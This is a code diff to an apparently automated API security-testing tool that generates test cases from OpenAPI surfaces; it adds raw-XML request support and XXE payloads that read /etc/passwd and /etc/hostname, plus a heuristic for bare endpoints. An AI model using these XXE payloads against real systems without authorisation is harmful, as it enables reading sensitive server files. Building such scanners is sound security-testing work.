@@ -79,6 +79,7 @@ CANONICAL_FAMILY_PAYLOADS: dict[str, dict[str, Any]] = {
     "XXE": {
         "query": '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>',
         "json": '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>',
+        "xml": '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>',
         "keywords": ["root:", "SECRET_KEY", "settings"],
         "campaign": "xxe",
     },
@@ -175,6 +176,10 @@ PAYLOAD_LIBRARY: dict[str, dict[str, list[str]]] = {
             '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><r>&xxe;</r>',
         ],
         "json": [
+            '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>',
+            '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><r>&xxe;</r>',
+        ],
+        "xml": [
             '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>',
             '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><r>&xxe;</r>',
         ],
@@ -348,7 +353,7 @@ class SynthesizedTestCase:
     family: str
     campaign: str
     param_name: str
-    request_type: str  # query, json, path, form, multipart
+    request_type: str  # query, json, path, form, multipart, xml
     baseline_payload: Any
     extra_fields: dict[str, Any] = field(default_factory=dict)
     bypass_keywords: list[str] = field(default_factory=list)
@@ -410,6 +415,67 @@ class OpenAPIPayloadSynthesizer:
                     logger.warning("Failed to parse source as JSON: %s", e)
                     self.surface_data = None
 
+    @staticmethod
+    def _derive_indicators(ep: dict[str, Any]) -> list[dict[str, Any]]:
+        """Suy potential_vulnerabilities cho endpoint trần bằng heuristic recon.
+
+        File surface do người dùng viết thường không có trường này; nếu bỏ
+        qua thì synthesizer sinh 0 case và rơi về FALLBACK_TEST_CASES — mọi
+        endpoint trong file đều không bao giờ được test đúng (lỗi XXE đợt 2:
+        POST /xml/ có body application/xml nhưng không có case nào). Dùng
+        đúng bộ đánh giá của APIReconAgent (như crawler vẫn làm) nên kết quả
+        khớp với luồng recon. Chỉ gọi khi endpoint chưa có indicator sẵn.
+        """
+        try:
+            from .recon import APIReconAgent, ParameterSpec, RequestBodyField, RequestBodySpec
+        except Exception:
+            return []
+        try:
+            params: list[Any] = []
+            for p in ep.get("parameters") or []:
+                if not isinstance(p, dict) or not p.get("name"):
+                    continue
+                schema = p.get("schema") or {}
+                params.append(
+                    ParameterSpec(
+                        name=str(p["name"]),
+                        location=str(p.get("location") or p.get("in") or "query"),
+                        param_type=str(schema.get("type") or p.get("param_type") or "string"),
+                    )
+                )
+            req_body = None
+            raw_body = ep.get("request_body") or {}
+            if isinstance(raw_body, dict) and raw_body:
+                fields = [
+                    RequestBodyField(
+                        name=str(f.get("name", "")),
+                        field_type=str(f.get("field_type") or "string"),
+                    )
+                    for f in raw_body.get("fields") or []
+                    if isinstance(f, dict) and f.get("name")
+                ]
+                req_body = RequestBodySpec(
+                    content_type=str(raw_body.get("content_type") or "application/json"),
+                    required=bool(raw_body.get("required", False)),
+                    fields=fields,
+                )
+            agent = APIReconAgent(target_base_url="http://localhost")
+            indicators = agent._evaluate_vulnerability_indicators(
+                path=str(ep.get("path", "")),
+                method=str(ep.get("method", "GET")).upper(),
+                summary=str(ep.get("summary", "")),
+                description=str(ep.get("description", "")),
+                parameters=params,
+                request_body=req_body,
+            )
+            return [
+                {"vuln_type": ind.vuln_type, "target_params": list(ind.target_params)}
+                for ind in indicators
+            ]
+        except Exception as exc:  # noqa: BLE001 - suy indicator lỗi thì bỏ qua
+            logger.warning("Không suy được indicator cho %s: %s", ep.get("path"), exc)
+            return []
+
     def synthesize_test_cases(self, campaign: str = "all", payload_variants: int = 1) -> list[dict[str, Any]]:
         """Synthesizes structured security test cases based on the loaded OpenAPI surface.
 
@@ -431,6 +497,12 @@ class OpenAPIPayloadSynthesizer:
             params = ep.get("parameters", [])
             req_body = ep.get("request_body") or {}
             body_fields = req_body.get("fields", [])
+
+            # Endpoint trần (không có potential_vulnerabilities): tự suy
+            # indicator bằng heuristic recon thay vì sinh 0 case rồi rơi
+            # về fallback (lỗi XXE đợt 2).
+            if not pot_vulns:
+                pot_vulns = self._derive_indicators(ep)
 
             # 1. Process explicit potential vulnerabilities
             for vuln in pot_vulns:
@@ -476,6 +548,15 @@ class OpenAPIPayloadSynthesizer:
                     if not primary_param:
                         path_p = [p for p in params if p.get("location") == "path"]
                         primary_param = path_p[0].get("name", "id") if path_p else "id"
+
+                # XML body (XXE): payload là toàn bộ body XML thô, gửi với
+                # Content-Type: application/xml — không đóng gói JSON (lỗi
+                # đợt 2: payload XXE bị gửi dạng {"data": "<xml...>"}).
+                elif vuln_type == "XXE" and "xml" in (req_body.get("content_type") or "").lower():
+                    req_type = "xml"
+                    baseline = cfg.get("xml") or cfg.get("query")
+                    if not primary_param and body_fields:
+                        primary_param = body_fields[0].get("name", "")
 
                 # Check if target is in request body (form-urlencoded from crawled HTML or JSON from OpenAPI)
                 elif method in ("POST", "PUT", "PATCH") and (body_fields or vuln_type == "MASS_ASSIGNMENT"):
